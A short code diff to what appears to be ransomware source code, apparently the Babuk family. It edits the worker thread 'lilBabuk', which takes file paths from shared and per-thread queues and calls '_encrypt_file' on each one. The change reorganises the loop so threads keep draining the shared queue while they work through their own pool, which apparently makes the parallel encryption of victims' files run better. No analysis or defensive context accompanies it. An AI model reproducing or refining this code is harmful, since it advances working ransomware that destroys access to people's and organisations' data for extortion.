@@ -673,13 +673,11 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
         }
     }
     else {
-        while ((path = _que_pop(&que_h, TRUE, &iError)) != 0) {
-            _encrypt_file(path);
-            _hfree(path);
-        }
-        while ((path = _que_pop(&que_f[((UINT_PTR)lpData - 2) % g_npools], TRUE, &iError)) != 0) {
-            _encrypt_file(path);
-            _hfree(path);
+        DWORD myb = ((UINT_PTR)lpData - 2) % g_npools;
+        while (TRUE) {
+            while ((path = _que_pop(&que_h, FALSE, &iError)) != 0) { _encrypt_file(path); _hfree(path); }
+            if ((path = _que_pop(&que_f[myb], TRUE, &iError)) != 0) { _encrypt_file(path); _hfree(path); }
+            else break;
         }
     }
     ExitThread(0);
